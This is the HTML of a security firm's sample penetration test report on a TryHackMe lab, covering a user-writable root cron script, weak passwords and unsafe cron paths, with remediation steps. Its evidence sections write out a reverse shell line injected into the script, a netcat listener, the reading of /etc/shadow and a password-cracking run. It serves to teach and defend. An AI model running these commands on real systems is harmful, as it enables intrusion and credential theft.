@@ -1,0 +1,511 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Cron job penetration test report, a sample, R3Security</title>
+  <meta name="description" content="A full sample penetration test report on a writable cron job run as root: a summary for the owner, the proof and the fix.">
+  <link rel="canonical" href="https://securedbyr3.com/reports/timed-jobs.html">
+  <meta property="og:site_name" content="R3Security">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Timed jobs: a cron job penetration test report">
+  <meta property="og:description" content="A full sample penetration test report on a writable cron job run as root: a summary for the owner, the proof and the fix.">
+  <meta property="og:url" content="https://securedbyr3.com/reports/timed-jobs.html">
+  <meta property="og:image" content="https://securedbyr3.com/img/share-the-way-in.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="A drawing: one line finds the gap in each of three floors and reaches the shop at the bottom.">
+  <meta name="twitter:card" content="summary_large_image">
+  <!-- part: links -->
+  <meta name="theme-color" content="#701420">
+  <link rel="icon" href="/favicon.ico" sizes="32x32">
+  <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+  <link rel="apple-touch-icon" href="/apple-touch-icon.png">
+  <link rel="preload" href="/fonts/plex-sans-semibold.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="preload" href="/fonts/barlow-400.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="stylesheet" href="/css/base.css">
+  <link rel="stylesheet" href="/css/brand.css">
+  <script src="/js/site.js" defer></script>
+  <!-- /part: links -->
+  <script src="/js/pay.js" defer></script>
+  <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Report",
+      "@id": "https://securedbyr3.com/reports/timed-jobs.html#report",
+      "headline": "Timed jobs: a cron job penetration test report",
+      "description": "A Linux server that runs a job on a timer with full rights, tested and written up in full.",
+      "isAccessibleForFree": true,
+      "author": {
+        "@type": "Person",
+        "@id": "https://securedbyr3.com/about.html#tom",
+        "name": "Tom Griffin",
+        "url": "https://securedbyr3.com/about.html"
+      },
+      "publisher": {
+        "@type": "Organization",
+        "@id": "https://securedbyr3.com/#company",
+        "name": "R3Security",
+        "url": "https://securedbyr3.com/"
+      },
+      "mainEntityOfPage": "https://securedbyr3.com/reports/timed-jobs.html"
+    }
+  ]
+}
+  </script>
+</head>
+<body data-name="Timed jobs">
+  <!-- part: top -->
+  <a class="skip" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap bar">
+      <a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a>
+      <button class="menu-btn" type="button" aria-expanded="false" aria-controls="site-nav">Menu</button>
+      <nav class="site-nav" id="site-nav" aria-label="Main">
+        <ul>
+          <li><a href="/reports.html">Sample reports</a></li>
+          <li><a href="/test.html">How a test goes</a></li>
+          <li><a href="/blog/">Blog</a></li>
+          <li><a href="/about.html">About</a></li>
+          <li><a href="/contact.html">Contact</a></li>
+          <li><a class="btn btn-primary" href="/request.html">Ask about a test</a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+  <!-- /part: top -->
+  <!-- Written by a script from the report itself. Correct the report, not this page. -->
+  <main id="main">
+    <section class="open-page">
+      <div class="wrap">
+        <p class="kicker">Sample report</p>
+        <h1>Timed jobs: a cron job penetration test report</h1>
+        <p class="lead">A Linux server that runs a job on a timer with full rights, tested and written up in full.</p>
+      </div>
+    </section>
+    <section class="band deep">
+      <div class="wrap one-report">
+        <p>A TryHackMe lab, January 2026. 3 weak spots, all marked high.</p>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Timed%20jobs%20report" data-window="buy-timed-jobs">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <div class="report-text" id="report">
+<section class="page">
+<p class="page-top"><b>R3Security</b><span>Penetration test report</span></p>
+<h2 class="r-h1">Owner&rsquo;s summary</h2>
+<p class="r-system">Practice system: <b>Timed jobs (cron)</b></p>
+<p class="r-lab">A TryHackMe practice lab, a server made to be broken into. Not a customer&rsquo;s system. Tested January 16, 2026.</p>
+<section>
+<h3 class="r-h2">What I found</h3>
+<p>The server ran a small script every minute with administrator rights. The script belonged to an ordinary user, who could change it. I signed in as that user, added one line to the script, waited for the next run, and had administrator control. Three weak spots, all marked high:</p>
+<ul class="r-spots">
+<li><span class="r-mark r-high">High</span><span>A script that runs as administrator on a timer can be changed by an ordinary user.</span></li>
+<li><span class="r-mark r-high">High</span><span>Weak passwords. As administrator I copied the stored password codes, and a common word list cracked one user&rsquo;s password in under a second.</span></li>
+<li><span class="r-mark r-high">High</span><span>Two more administrator jobs do not control which file they run. One runs a file from the temporary folder, where any user can create files. The other calls its script by short name, without its full address. I found this by reading the schedule and did not try it.</span></li>
+</ul>
+</section>
+<section>
+<h3 class="r-h2">What it would mean for a business</h3>
+<p>In a real business set up this way, anyone who gets into that one ordinary account could take over the whole server within a minute. They could read every file, add hidden ways back in, install ransomware or destroy the logs. Weak passwords make it worse, because people often use the same password on other systems.</p>
+</section>
+<section>
+<h3 class="r-h2">What to fix first</h3>
+<ol class="r-order">
+<li><b>Right away</b><span>Within 24 hours: move every script that runs on a timer as administrator to a folder only the administrator can change, and make the administrator its owner. Check all timed jobs and the rights on their files, give each script its full address, and delete jobs whose script is gone.</span></li>
+<li><b>Next</b><span>Within 7 days: have all users set new passwords, and require long ones that are not on lists of stolen passwords.</span></li>
+<li><b>Later</b><span>Watch important system files for changes, add a second sign-in step, and set a written standard for server setup that is checked automatically.</span></li>
+</ol>
+</section>
+<p class="page-foot"><span>Tom Griffin, R3Security</span><span>Then the technical report, for whoever does the fixing</span></p>
+</section>
+<section class="page">
+<header class="r-cover">
+<p class="r-kicker">Practice lab report</p>
+<h2 class="r-h1">Security Assessment Report</h2>
+<p class="r-sub">CronJob Privilege Escalation - Educational Lab Environment Analysis</p>
+<p class="r-by">Conducted by <strong>R3Security</strong></p>
+<p class="r-by">Cybersecurity Engineer: Tom Griffin</p>
+</header>
+<div class="r-notice">
+<h3 class="r-h2">Important legal disclaimer</h3>
+<h4 class="r-h3">Educational and reference purposes only</h4>
+<p>This penetration test report is based on a controlled lab environment provided by TryHackMe for educational and training purposes. <strong>This is NOT a report of a real production environment.</strong> This document is intended solely as a reference template for organizations whose infrastructure configurations mirror the vulnerabilities identified in this lab scenario.</p>
+<p><strong>R3Security is not affiliated with, endorsed by, or connected to TryHackMe in any capacity.</strong> TryHackMe bears no responsibility for the content, findings, recommendations, or any use of this report. TryHackMe did not commission, review, approve, or participate in the creation of this assessment report.</p>
+<p><strong>Use of This Report:</strong> Recipients should use this report solely as educational reference material. Any implementation of security measures based on this report should be performed by qualified security professionals within your own authorized environment. R3Security assumes no liability for actions taken based on this educational documentation.</p>
+</div>
+<dl class="r-meta">
+<div><dt>Client</dt><dd>Ubuntu Server Environment</dd></div>
+<div><dt>Assessment date</dt><dd>January 16, 2026</dd></div>
+<div><dt>Target system</dt><dd>A TryHackMe lab server</dd></div>
+<div><dt>Assessment type</dt><dd>Educational Lab Analysis - CronJob Privilege Escalation</dd></div>
+<div><dt>Tester</dt><dd>Tom Griffin, R3Security</dd></div>
+<div><dt>Report status</dt><dd>Final</dd></div>
+</dl>
+<h3 class="r-h2">Executive Summary</h3>
+<p><strong>Lab Environment Context:</strong> This assessment was conducted within a TryHackMe educational lab environment designed to demonstrate CronJob privilege escalation vulnerabilities. The findings documented herein reflect vulnerabilities intentionally configured within this training scenario.</p>
+<p>During my security assessment of this Ubuntu server lab environment, I identified a <strong>HIGH severity privilege escalation vulnerability</strong> that would allow an unprivileged user to gain complete root access through the exploitation of improperly secured cron job scripts in a production environment with similar configurations.</p>
+<p>The vulnerability stems from a fundamental security misconfiguration: a cron job script executed as root while writable by an ordinary user. Specifically, the script <strong>/home/karen/backup.sh</strong> runs every minute as root but can be modified by the low-privileged user &ldquo;karen.&rdquo; This allowed me to inject a reverse shell payload into the script, which was then automatically executed with root privileges, granting immediate and complete system compromise.</p>
+<p>The same schedule holds two more root jobs that do not control which file they run (Finding #3). I found them by reading the schedule and did not try them.</p>
+<p><strong>If your production environment mirrors this configuration,</strong> immediate action is required to prevent potential system compromise and unauthorized access to protected data. An attacker exploiting this vulnerability would gain unrestricted root access to the system, enabling data exfiltration, lateral movement, persistent backdoor installation, and complete control over system operations.</p>
+<h3 class="r-h2">Risk Summary</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>#</th><th>Finding</th><th>Severity</th><th class="r-n">CVSS Score</th><th>Status</th></tr></thead>
+<tbody>
+<tr><td>1</td><td>Writable Root CronJob Script - Privilege Escalation</td><td><span class="r-mark r-high">High</span></td><td>8.8</td><td>Exploited</td></tr>
+<tr><td>2</td><td>Weak Password Policy - Credential Compromise</td><td><span class="r-mark r-high">High</span></td><td>7.5</td><td>Exploited</td></tr>
+<tr><td>3</td><td>Unsafe Script Paths in Two Root CronJobs - Privilege Escalation</td><td><span class="r-mark r-high">High</span></td><td>7.8</td><td>Identified</td></tr>
+</tbody>
+</table></div>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #1: Writable Root CronJob Script Enables Privilege Escalation</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>A critical security misconfiguration exists in the system&rsquo;s cron job implementation where a script executed as root (/home/karen/backup.sh) has overly permissive file permissions allowing modification by unprivileged users. This creates a trivial privilege escalation path from any compromised low-privileged account to complete root access.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>The system&rsquo;s /etc/crontab file contains 4 user-defined cron jobs that execute as root every minute. During my enumeration, I identified that the script /home/karen/backup.sh is executed by root but has read/write permissions for the user &ldquo;karen&rdquo; (permissions: -rw-r--r--). This fundamental violation of the principle of least privilege allows any user with write access to inject arbitrary commands that will be executed with root privileges when the cron job runs.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: CronTab Configuration Analysis</h6>
+<p>Examination of /etc/crontab revealed multiple root-owned cron jobs:</p>
+<pre tabindex="0">$ cat /etc/crontab
+<span class="r-c"># System-wide crontab entries (truncated for relevance)</span>
+* * * * * root /antivirus.sh
+* * * * * root antivirus.sh
+* * * * * root /home/karen/backup.sh <span class="r-c"># Vulnerable script</span>
+* * * * * root /tmp/test.py</pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: File Permissions Analysis</h6>
+<p>Verification of file permissions on the vulnerable script:</p>
+<pre tabindex="0">$ ls -la /home/karen/backup.sh
+-rw-r--r-- 1 karen karen 77 Jun 20 2021 backup.sh
+<span class="r-c"># Script is owned by 'karen' and writable by the owner despite executing as root</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Privilege Escalation Exploit</h6>
+<p>I modified the backup.sh script to inject a reverse shell payload:</p>
+<pre tabindex="0">$ nano /home/karen/backup.sh
+#!/bin/bash
+cd /home/admin/1/2/3/Results
+zip -r /home/admin/download.zip ./*
+bash -i &gt;&amp; /dev/tcp/192.168.134.181/3117 0&gt;&amp;1 <span class="r-c"># Injected reverse shell</span>
+$ chmod +x /home/karen/backup.sh <span class="r-c"># Made script executable</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Root Shell Obtained</h6>
+<p>After waiting for the cron job to execute, I received a root shell on my listening netcat instance:</p>
+<pre tabindex="0"><span class="r-c"># Attacker machine</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm]
+└─$ nc -nvlp 3117
+listening on [any] 3117 ...
+connect to [192.168.134.181] from (UNKNOWN) [10.82.181.43] 34734
+root@ip-10-82-181-43:~# <span class="r-c"># Root access achieved</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete System Compromise:</strong> Attackers gain unrestricted root access to the entire system, bypassing all security controls and authentication mechanisms.</li>
+<li><strong>Data Breach Risk:</strong> Root access enables reading of all sensitive files including /etc/shadow (password hashes), application databases, configuration files, and proprietary business data.</li>
+<li><strong>Persistence and Backdoors:</strong> Attackers can install permanent backdoors, create privileged user accounts, and maintain long-term access even after initial vulnerabilities are patched.</li>
+<li><strong>Lateral Movement:</strong> Compromised systems can serve as pivot points to attack other systems in the network, potentially compromising the entire infrastructure.</li>
+<li><strong>Compliance Violations:</strong> Unauthorized privileged access constitutes a breach under regulations such as PCI-DSS, HIPAA, GDPR, and SOX, potentially resulting in significant fines and legal liability.</li>
+<li><strong>Operational Disruption:</strong> Root access allows attackers to modify system configurations, install ransomware, destroy logs, or cause system-wide outages.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Secure Cron Job Scripts (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Read the script first, in case it was already changed</span>
+sudo cat /home/karen/backup.sh
+<span class="r-c"># Move it to a folder that only root can write to. In a user's own</span>
+<span class="r-c"># folder, that user can still swap the file, whoever owns it</span>
+sudo mv /home/karen/backup.sh /usr/local/sbin/backup.sh
+sudo chown root:root /usr/local/sbin/backup.sh
+sudo chmod 700 /usr/local/sbin/backup.sh
+<span class="r-c"># Point the cron line at the new place</span>
+sudo nano /etc/crontab
+* * * * * root /usr/local/sbin/backup.sh
+<span class="r-c"># Verify permissions of the script and of its folder</span>
+sudo ls -l /usr/local/sbin/backup.sh
+<span class="r-c"># Should show: -rwx------ 1 root root</span>
+ls -ld /usr/local/sbin
+<span class="r-c"># Should show root as the owner, and no write right for others</span></pre>
+</li>
+<li><strong>Short-term: Audit All Cron Jobs (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Review system-wide crontab</span>
+cat /etc/crontab
+<span class="r-c"># Check all user crontabs</span>
+for user in $(cut -f1 -d: /etc/passwd); do
+  echo "Crontab for $user:"
+  sudo crontab -u $user -l 2&gt;/dev/null
+done
+<span class="r-c"># Audit file permissions on all cron scripts</span>
+find /etc/cron* -type f -exec ls -la {} \;</pre>
+</li>
+<li><strong>Medium-term: Implement File Integrity Monitoring (P2 - High Priority)</strong>
+<p>Deploy file integrity monitoring (FIM) solutions such as AIDE, Tripwire, or OSSEC to detect unauthorized modifications to critical system scripts and cron jobs. Configure alerts for any changes to files in /etc/cron*, /var/spool/cron/, and custom cron script locations.</p>
+</li>
+<li><strong>Medium-term: Principle of Least Privilege (P2 - High Priority)</strong>
+<p>Review all cron jobs to ensure they run with the minimum necessary privileges. If a script doesn&rsquo;t require root access, configure it to run as a less-privileged service account. Use sudo with specific command restrictions when elevated privileges are necessary for only portions of a script.</p>
+</li>
+<li><strong>Long-term: Security Hardening Standards (P3 - Medium Priority)</strong>
+<p>Establish and enforce organizational security baseline standards that include proper file permissions, cron job security guidelines, and regular security audits. Implement automated compliance checking tools to continuously verify adherence to security policies.</p>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #2: Weak Password Policy Enables Hash Cracking</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>After achieving root access through the cron job vulnerability, I was able to extract password hashes from the /etc/shadow file. Analysis revealed that user accounts are protected by weak passwords that can be cracked using standard password cracking tools and commonly available wordlists.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>The user &ldquo;matt&rdquo; had a SHA-512 password hash that was successfully cracked in under 1 second using John the Ripper with the rockyou.txt wordlist. This indicates the password is a common dictionary word with no complexity requirements enforced, making it vulnerable to both online and offline brute-force attacks.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Shadow File Extraction</h6>
+<p>With root access, I extracted password hashes from /etc/shadow:</p>
+<pre tabindex="0">root@ip-10-82-181-43:~# cat /etc/shadow
+<span class="r-c"># Truncated output - showing relevant entries</span>
+karen:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+matt:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Password Cracking Results</h6>
+<p>Hash cracking using John the Ripper:</p>
+<pre tabindex="0">┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm]
+└─$ john --wordlist=/usr/share/wordlists/rockyou.txt matthash.txt
+Using default input encoding: UTF-8
+Loaded 1 password hash (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2 4x])
+Cost 1 (iteration count) is 5000 for all loaded hashes
+Will run 3 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span> (matt)
+1g 0:00:00:00 DONE (2026-01-16 15:11) 7.692g/s 2953p/s 2953c/s 2953C/s
+<span class="r-c"># Password cracked in under 1 second</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Account Compromise:</strong> Weak passwords enable unauthorized access to user accounts through brute-force attacks or credential stuffing.</li>
+<li><strong>Credential Reuse Risk:</strong> Users who employ weak passwords often reuse them across multiple systems, potentially exposing other corporate resources.</li>
+<li><strong>Extended Attack Surface:</strong> Compromised accounts provide initial foothold for attackers to perform reconnaissance and lateral movement within the network.</li>
+<li><strong>Compliance Failures:</strong> Weak password policies violate requirements in security frameworks such as NIST 800-63B, PCI-DSS, and CIS Controls.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Force Password Reset (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Force password change on next login for compromised accounts</span>
+sudo passwd --expire matt
+sudo passwd --expire karen
+<span class="r-c"># Set minimum password requirements in /etc/security/pwquality.conf</span>
+<span class="r-c"># Length matters more than symbols. This follows NIST SP 800-63B, revision 4</span>
+minlen = 15
+dcredit = 0
+ucredit = 0
+lcredit = 0
+ocredit = 0
+dictcheck = 1 <span class="r-c"># Refuse common words</span></pre>
+</li>
+<li><strong>Short-term: Implement Password Policy (P1 - Critical Priority)</strong>
+<p>Configure PAM (Pluggable Authentication Modules) to enforce strong password policies including a minimum length of 15 characters, a check of each new password against lists of common and stolen passwords, and account lockout after failed login attempts. Do not demand a mix of character types or regular changes. Change a password when there is a sign that someone else knows it.</p>
+</li>
+<li><strong>Medium-term: Multi-Factor Authentication (P2 - High Priority)</strong>
+<p>Deploy multi-factor authentication (MFA) for all user accounts, particularly for SSH access and privileged accounts. Consider solutions like Google Authenticator (PAM module), Duo Security, or hardware tokens (YubiKey).</p>
+</li>
+<li><strong>Long-term: Regular Password Audits (P3 - Medium Priority)</strong>
+<p>Implement quarterly password audits using tools like hashcat or John the Ripper to proactively identify weak passwords. Force users with crackable passwords to change them immediately.</p>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #3: Unsafe Script Paths in Two Root CronJobs</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>Two more jobs in /etc/crontab run as root every minute and do not control which file they run. One runs /tmp/test.py, a file in the system&rsquo;s temporary folder, where any user can normally create files. The other calls antivirus.sh by its short name, without a folder, so root runs the first file with that name in the search path.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>If /tmp/test.py is missing, any user on the server can create it, and root would run it within a minute. If it exists, whoever owns it decides what root runs. For antivirus.sh, the PATH line in the same schedule lists six folders, and the system searches them in order. A user who can write to one of those folders could put a file named antivirus.sh there, ahead of the real one or in place of a missing one.</p>
+<p>This finding is marked Identified and not Exploited. I found it by reading the schedule and did not try either job. My evidence is the schedule itself. It does not show whether the two files exist, or who can write to the six folders. I rated the finding High because the result would be the same root control as in Finding #1. The score is lower, 7.8 against 8.8, because an attack depends on those two points.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Two Root Jobs in the Schedule</h6>
+<p>The system&rsquo;s schedule sets the search path and names both jobs:</p>
+<pre tabindex="0">$ cat /etc/crontab
+<span class="r-c"># Only the lines for this finding are shown</span>
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+* * * * * root antivirus.sh <span class="r-c"># Short name, no folder</span>
+* * * * * root /tmp/test.py <span class="r-c"># In the temporary folder</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Complete System Compromise:</strong> Either job could give an ordinary user the same root control as Finding #1, within a minute.</li>
+<li><strong>Survives the First Fix:</strong> Securing backup.sh does not change these two jobs. They stay open until their own lines are corrected or removed.</li>
+<li><strong>Hidden Risk in Forgotten Jobs:</strong> A job that keeps running after its script was moved or deleted leaves a name that someone else can use.</li>
+<li><strong>Compliance Risk:</strong> Unreviewed root jobs conflict with the secure configuration and least privilege requirements of frameworks such as PCI-DSS and CIS Controls.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>Immediate: Stop Both Jobs and Check Their Files (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Put a # in front of both lines, so neither job runs while you work</span>
+sudo nano /etc/crontab
+<span class="r-c"># Does each script exist, and who can change it?</span>
+ls -l /tmp/test.py
+<span class="r-c"># Which antivirus.sh does the short name find? No answer means none</span>
+env PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin \
+  sh -c 'command -v antivirus.sh'</pre>
+</li>
+<li><strong>Immediate: Remove Old Jobs and Give the Rest Full Paths (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Script missing or no longer needed: delete its line from /etc/crontab</span>
+<span class="r-c"># Script needed: put a copy that root owns in a folder only root can write to</span>
+sudo install -o root -g root -m 700 /tmp/test.py /usr/local/sbin/test.py
+<span class="r-c"># Read the copy before root runs it, in case it was already changed</span>
+sudo cat /usr/local/sbin/test.py
+<span class="r-c"># Do the same for antivirus.sh, then write both lines with the full path</span>
+* * * * * root /usr/local/sbin/antivirus.sh
+* * * * * root /usr/local/sbin/test.py</pre>
+</li>
+<li><strong>Short-term: Set a Safe PATH in the Schedule (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># At the top of /etc/crontab, list only folders that only root can write to</span>
+PATH=/usr/sbin:/usr/bin:/sbin:/bin
+<span class="r-c"># Verify the folders, and the one that holds the scripts</span>
+ls -ldL /usr/sbin /usr/bin /sbin /bin /usr/local/sbin
+<span class="r-c"># Should show root as the owner, and no write right for others</span></pre>
+</li>
+</ol>
+</section>
+<h3 class="r-h2">Attack Chain Summary</h3>
+<p>The following diagram illustrates how an attacker with basic user access can achieve complete system compromise:</p>
+<pre tabindex="0">[1] Initial Access (Low-Privileged User)
+    ↓
+    User "karen" account accessed via SSH with credentials karen:<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+
+[2] Enumeration Phase
+    ↓
+    Command: cat /etc/crontab
+    Discovery: 4 user-defined cron jobs running as root every minute
+    Files identified:
+    • /antivirus.sh
+    • antivirus.sh ← Short name, no folder (Finding #3, not tried)
+    • /home/karen/backup.sh ← Writable by karen
+    • /tmp/test.py ← In the temporary folder (Finding #3, not tried)
+
+[3] Vulnerability Research &amp; Exploitation
+    ↓
+    File permission analysis: ls -la /home/karen/backup.sh
+    Result: -rw-r--r-- 1 karen karen (writable by current user)
+    Payload injection:
+    • Modified backup.sh to include reverse shell
+    • Command: bash -i &gt;&amp; /dev/tcp/192.168.134.181/3117 0&gt;&amp;1
+    • Made executable: chmod +x /home/karen/backup.sh
+
+[4] Privilege Escalation
+    ↓
+    Netcat listener established on attacker machine
+    Waited for cron execution (max 60 seconds)
+    Reverse shell connection received with root privileges
+    Result: root@ip-10-82-181-43
+
+[5] Post-Exploitation Activities
+    ↓
+    • Retrieved flag: cat /home/ubuntu/flag5.txt → <span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+    • Extracted password hashes: cat /etc/shadow
+    • Cracked user passwords using John the Ripper
+    • Potential actions: Install backdoors, exfiltrate data, pivot to other systems</pre>
+<div>
+<h3 class="r-h2">Recommendations Priority Matrix</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>Priority</th><th>Action</th><th>Timeline</th><th>Effort</th></tr></thead>
+<tbody>
+<tr><td>P1</td><td>Move all root cron job scripts to a folder only root can write to (chown root:root, chmod 700)</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Remove root cron jobs whose script is missing, and give the rest full paths to scripts in that folder</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Audit all system cron jobs and verify file permissions</td><td class="r-n">Immediate (0-24 hours)</td><td>Medium</td></tr>
+<tr><td>P1</td><td>Force password reset for all users, and require long passwords checked against known stolen ones</td><td class="r-n">Short-term (1-7 days)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Set PATH in /etc/crontab to folders only root can write to</td><td class="r-n">Short-term (1-7 days)</td><td>Low</td></tr>
+<tr><td>P2</td><td>Implement file integrity monitoring for critical system files</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Deploy multi-factor authentication for SSH and privileged access</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+<tr><td>P3</td><td>Establish security hardening baseline and automated compliance checking</td><td class="r-n">Long-term (1-3 months)</td><td>High</td></tr>
+</tbody>
+</table></div>
+</div>
+<p class="r-signoff"><b>Tom Griffin, R3Security</b> · Assessment date: January 16, 2026 · Write-up completed December 31, 2026</p>
+</section>
+        </div>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Timed%20jobs%20report" data-window="buy-timed-jobs">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <p><a href="/reports.html">All six sample reports</a></p>
+      </div>
+    </section>
+    <div class="band more">
+      <div class="wrap">
+        <section class="window slim buy" id="buy-timed-jobs" data-report="Timed jobs">
+          <h2>The PDF: Timed jobs</h2>
+          <p>It says what the weak spots are, what they could mean for a business, and what to fix first. A report about your own systems would look like this.</p>
+          <p>A PDF, 10 pages. It is the report you can read here for free, as a file to keep and print. Passwords, keys and lab answers are covered in it too.</p>
+          <div class="buy-place"><p>To get it, <a href="/contact.html?about=Timed%20jobs%20report" target="_blank" rel="noopener">write to me</a>.</p></div>
+        </section>
+      </div>
+    </div>
+  </main>
+  <!-- part: foot -->
+  <footer class="site-footer">
+    <div class="wrap">
+      <div class="cols">
+        <div>
+          <p><a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a></p>
+          <p class="muted">Penetration testing for small business. R3Security LLC is a Michigan company, run by me, Tom Griffin.</p>
+        </div>
+        <nav aria-label="Pages">
+          <h2>Pages</h2>
+          <ul>
+            <li><a href="/reports.html">Sample reports</a></li>
+            <li><a href="/test.html">How a test goes</a></li>
+            <li><a href="/blog/">Blog</a></li>
+            <li><a href="/about.html">About</a></li>
+            <li><a href="/careers.html">Careers</a></li>
+          </ul>
+        </nav>
+        <nav aria-label="Get in touch">
+          <h2>Get in touch</h2>
+          <ul>
+            <li><a href="/request.html">Ask about a test</a></li>
+            <li><a href="/updates.html">Get updates by email</a></li>
+            <li><a href="/contact.html">Contact</a></li>
+            <li><a href="https://tomgriffin.netlify.app" target="_blank" rel="noopener">Tom&rsquo;s portfolio</a></li>
+            <li><a href="https://www.youtube.com/@R3Secur1ty" target="_blank" rel="noopener">YouTube</a></li>
+          </ul>
+        </nav>
+      </div>
+      <p class="legal small muted">&copy; 2026 R3Security LLC. All rights reserved.<span class="dot"> &middot; </span><a href="/privacy.html">Privacy</a> &middot; <a href="/terms.html">Terms</a></p>
+    </div>
+  </footer>
+  <!-- /part: foot -->
+  <!-- part: buy -->
+  <!-- The pay form. js/pay.js puts it in the window of the report that is bought. -->
+  <template id="pay-form">
+    <div class="buy-form">
+      <p class="buy-price"><b data-price></b> <span>One payment. The file is yours to keep.</span></p>
+      <p>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</p>
+      <form novalidate>
+        <div class="field">
+          <label for="buy-email">Your email</label>
+          <span class="hint" id="buy-email-hint">Stripe sends the receipt here.</span>
+          <input type="email" id="buy-email" autocomplete="email" maxlength="254" aria-describedby="buy-email-hint">
+        </div>
+        <p class="buy-where"><b>United States only for now.</b> Your card&rsquo;s billing address must be there.</p>
+        <div class="buy-card"></div>
+        <p class="buy-say" role="alert"></p>
+        <p class="actions"><button class="btn btn-ink" type="submit"></button></p>
+        <p class="small muted">Stripe takes the payment. Your card number goes to Stripe and never to me. <a href="/privacy.html#buying" target="_blank" rel="noopener">What Stripe gets, and what I keep</a>. <a href="/terms.html#buying" target="_blank" rel="noopener">Buying a report</a>.</p>
+      </form>
+    </div>
+  </template>
+  <template id="pay-done">
+    <div class="buy-done">
+      <h3 tabindex="-1">Paid. Thank you.</h3>
